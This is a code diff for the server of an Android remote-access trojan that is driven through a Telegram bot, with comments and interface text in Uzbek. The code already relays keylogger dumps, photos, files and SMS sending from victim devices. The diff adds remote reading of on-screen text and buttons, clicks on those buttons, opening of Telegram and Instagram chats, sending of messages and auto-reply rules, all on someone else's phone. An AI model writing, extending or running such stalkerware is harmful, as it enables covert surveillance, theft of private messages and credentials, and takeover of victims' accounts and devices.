@@ -14,10 +14,10 @@ const devices = new Map();
 const commands = new Map();
 const results = new Map();
 
-const pendingPrompt = new Map();     // chatId -> { deviceId, type }
-const pendingAppAction = new Map();  // chatId -> { deviceId, action }
-const lastApps = new Map();          // deviceId -> [{ label, pkg }]
-const lastFiles = new Map();         // deviceId -> { dir, entries }
+const pendingPrompt = new Map();
+const pendingAppAction = new Map();
+const lastApps = new Map();
+const lastFiles = new Map();
 
 let bot = null;
 let botReady = false;
@@ -107,7 +107,27 @@ app.post('/api/report', async (req, res) => {
 
     if (!chatId || !bot || !botReady) return res.json({ ok: true });
 
-    // photolist -> har bir rasmni getphoto orqali yuborish
+    // msg_buttons -> ekrandagi tugmalarni inline tugmaga aylantirish
+    if (command === 'msg_buttons') {
+      try {
+        const buttons = JSON.parse(text);
+        if (Array.isArray(buttons) && buttons.length) {
+          const rows = [];
+          buttons.slice(0, 30).forEach((b, idx) => {
+            const label = (b.text || b.desc || '?').toString().slice(0, 32);
+            rows.push([{ text: `${idx}. ${label}`, callback_data: `mclick:${dev.deviceId}:${idx}` }]);
+          });
+          rows.push([{ text: '🔄 Yangilash', callback_data: `run:${dev.deviceId}:msg_buttons` }]);
+          rows.push([{ text: '⬅️ Messenjerlar', callback_data: `dmenu:${dev.deviceId}:msg` }]);
+          await bot.sendMessage(chatId, `🔘 Ekrandagi tugmalar (${buttons.length} ta). Birini tanlang:`, {
+            reply_markup: { inline_keyboard: rows }
+          });
+          return res.json({ ok: true });
+        }
+      } catch (e) { /* JSON emas */ }
+    }
+
+    // photolist
     if (command === 'photolist') {
       const paths = text.split('\n').map(s => s.trim())
         .filter(s => s.length > 0 && !s.startsWith('Rasmlar') && !s.startsWith('Ruxsat'));
@@ -121,7 +141,7 @@ app.post('/api/report', async (req, res) => {
       return res.json({ ok: true });
     }
 
-    // allapps -> ilova tanlash tugmalari
+    // allapps
     if (command === 'allapps') {
       const pend = pendingAppAction.get(chatId);
       if (pend && pend.deviceId === dev.deviceId) {
@@ -146,7 +166,7 @@ app.post('/api/report', async (req, res) => {
       }
     }
 
-    // files -> fayl brauzer tugmalari
+    // files
     if (command === 'files') {
       const lines = text.split('\n');
       const head = (lines[0] || '').trim();
@@ -172,7 +192,7 @@ app.post('/api/report', async (req, res) => {
       return res.json({ ok: true });
     }
 
-    // keylog_dump -> text/plain fayl
+    // keylog_dump
     if (command === 'keylog_dump') {
       if (text.startsWith('DATA:text/plain:')) {
         const base64 = text.slice('DATA:text/plain:'.length);
@@ -187,24 +207,28 @@ app.post('/api/report', async (req, res) => {
       return res.json({ ok: true });
     }
 
-    // keylog_get -> maxsus format
     if (command === 'keylog_get') {
       const preview = text.length > 4000 ? text.slice(0, 4000) + '\n...[qisqartirildi]' : text;
       await bot.sendMessage(chatId, `🔑 KEYLOGGER\n📱 ${dev.deviceId} (${dev.model})\n──────────\n${preview}`);
       return res.json({ ok: true });
     }
 
-    // keylog_on / keylog_off -> maxsus format
     if (command === 'keylog_on' || command === 'keylog_off') {
       const emoji = command === 'keylog_on' ? '🔓' : '🔒';
       await bot.sendMessage(chatId, `${emoji} ${text}`);
       return res.json({ ok: true });
     }
 
-    // diag -> diagnostika maxsus format
     if (command === 'diag') {
       const preview = text.length > 4000 ? text.slice(0, 4000) + '\n...[qisqartirildi]' : text;
       await bot.sendMessage(chatId, `🩺 DIAGNOSTIKA\n📱 ${dev.deviceId} (${dev.model})\n──────────\n${preview}`);
+      return res.json({ ok: true });
+    }
+
+    if (command && command.startsWith('msg_')) {
+      const preview = text.length > 4000 ? text.slice(0, 4000) + '\n...[qisqartirildi]' : text;
+      const label = command.replace('msg_', '💬 ').toUpperCase();
+      await bot.sendMessage(chatId, `${label}\n📱 ${dev.deviceId} (${dev.model})\n──────────\n${preview}`);
       return res.json({ ok: true });
     }
 
@@ -277,6 +301,7 @@ function deviceHomeMenu(deviceId) {
       [B("🖼 Media", `dmenu:${deviceId}:med`), B("📍 Aloqa", `dmenu:${deviceId}:com`)],
       [B("⚙️ Boshqaruv", `dmenu:${deviceId}:ctl`), B("🔐 Xavfsizlik", `dmenu:${deviceId}:sec`)],
       [B("🔑 Keylogger", `dmenu:${deviceId}:key`), B("🩺 Diagnostika", `dmenu:${deviceId}:sys`)],
+      [B("💬 Messenjerlar", `dmenu:${deviceId}:msg`), B("📱 Telefon boshqaruvi", `dmenu:${deviceId}:phone`)],
       [B("⬅️ Qurilmalar", 'menu:devices')]
     ]
   };
@@ -362,6 +387,28 @@ function sectionKeyboard(section, deviceId) {
         [B("🩺 Diagnostika", r('diag'))],
         [back]
       ];
+    case 'msg':
+      return [
+        [B("📖 Ekran matni", r('msg_screen')), B("🔘 Ekran tugmalari", r('msg_buttons'))],
+        [B("🏠 Bosh ekran", r('msg_home')), B("⬅️ Orqaga (Back)", r('msg_back'))],
+        [B("🪟 So'nggi ilovalar", r('msg_recents')), B("💡 Ekranni yoqish", r('msg_power_on'))],
+        [B("🔍 Chat ochish (Telegram)", `run:${deviceId}:msg_open_tg`)],
+        [B("🔍 Chat ochish (Instagram)", `run:${deviceId}:msg_open_ig`)],
+        [B("📋 Chatlar ro'yxati", r('msg_list'))],
+        [B("✉️ Xabar yuborish (Test)", `run:${deviceId}:msg_send_test`)],
+        [B("✅ Avto javob ON", r('msg_auto_on')), B("❌ Avto javob OFF", r('msg_auto_off'))],
+        [B("📄 Qoidalar (JSON)", r('msg_auto_json')), B("🗑 Tozalash", r('msg_auto_clear'))],
+        [B("⬅️ Orqaga", `sel:${deviceId}`)]
+      ];
+    case 'phone':
+      return [
+        [B("💡 Ekranni yoqish", r('msg_power_on')), B("🏠 Bosh ekran", r('msg_home'))],
+        [B("⬅️ Back", r('msg_back')), B("🪟 So'nggi ilovalar", r('msg_recents'))],
+        [B("☀️ Yorqinlik 100%", `bri:${deviceId}:100`), B("🔊 Ovoz 100%", `vol:${deviceId}:100`)],
+        [B("📸 Skrinshot", r('screenshot')), B("📺 Ekran ruxsati", r('screen'))],
+        [B("🔘 Ekran tugmalari", r('msg_buttons'))],
+        [B("⬅️ Orqaga", `dmenu:${deviceId}:msg`)]
+      ];
     default:
       return deviceHomeMenu(deviceId).inline_keyboard;
   }
@@ -372,7 +419,13 @@ const PROMPTS = {
   call: { text: '📞 Telefon raqamni yuboring:', cmd: 'call' },
   sms: { text: "📤 SMS: raqam|matn ko'rinishida yuboring:", cmd: 'sendsms' },
   clip: { text: "📋 Clipboardga yoziladigan matnni yuboring:", cmd: 'clipboard_set' },
-  dl: { text: '⬇️ Fayl URL manzilini yuboring:', cmd: 'download' }
+  dl: { text: '⬇️ Fayl URL manzilini yuboring:', cmd: 'download' },
+  msgopen: { text: '🔍 Chat nomini yuboring (masalan: Telegram yoki Instagram):', cmd: 'msg_open' },
+  msgsend: { text: '✉️ Yuboriladigan xabar matnini kiriting:', cmd: 'msg_send' },
+  msgclick: { text: '👆 Tugma raqamini kiriting (masalan: 0, 1, 2...):', cmd: 'msg_click' },
+  msgtype: { text: '📝 Matn maydoniga yoziladigan matnni kiriting:', cmd: 'msg_type' },
+  msgrule: { text: "➕ Qoida: kalit|javob ko'rinishida yuboring:", cmd: 'msg_auto_set' },
+  msgdef: { text: '📝 Default avto javob matnini kiriting:', cmd: 'msg_auto_default' }
 };
 
 // ================== BOT ==================
@@ -447,11 +500,36 @@ function registerHandlers(b) {
           reply_markup: { inline_keyboard: sectionKeyboard(section, deviceId) }
         });
       }
+      if (data.startsWith('mclick:')) {
+        const parts = data.split(':');
+        const deviceId = parts[1], idx = parseInt(parts[2], 10);
+        queueCmd(deviceId, 'msg_click', { raw: String(idx) }, chatId);
+        return b.sendMessage(chatId, `👆 Tugma ${idx} bosilmoqda...`);
+      }
       if (data.startsWith('run:')) {
         const parts = data.split(':');
-        const deviceId = parts[1], cmd = parts[2];
+        const deviceId = parts[1];
+        const cmd = parts.slice(2).join(':');
         const dev = devices.get(deviceId);
         if (!dev) return b.sendMessage(chatId, 'Qurilma topilmadi.');
+
+        if (cmd === 'msg_open_tg') {
+          queueCmd(deviceId, 'msg_open', { raw: 'Telegram' }, chatId);
+          return b.sendMessage(chatId, '⏳ Telegram chat ochilmoqda...');
+        }
+        if (cmd === 'msg_open_ig') {
+          queueCmd(deviceId, 'msg_open', { raw: 'Instagram' }, chatId);
+          return b.sendMessage(chatId, '⏳ Instagram chat ochilmoqda...');
+        }
+        if (cmd === 'msg_send_test') {
+          queueCmd(deviceId, 'msg_send', { raw: 'Test xabar' }, chatId);
+          return b.sendMessage(chatId, '⏳ Test xabar yuborilmoqda...');
+        }
+        if (cmd === 'msg_buttons') {
+          queueCmd(deviceId, 'msg_buttons', {}, chatId);
+          return b.sendMessage(chatId, '⏳ Ekran tugmalari olinmoqda...');
+        }
+
         queueCmd(deviceId, cmd, {}, chatId);
         return b.sendMessage(chatId, `⏳ ${cmd} → ${dev.model}`);
       }
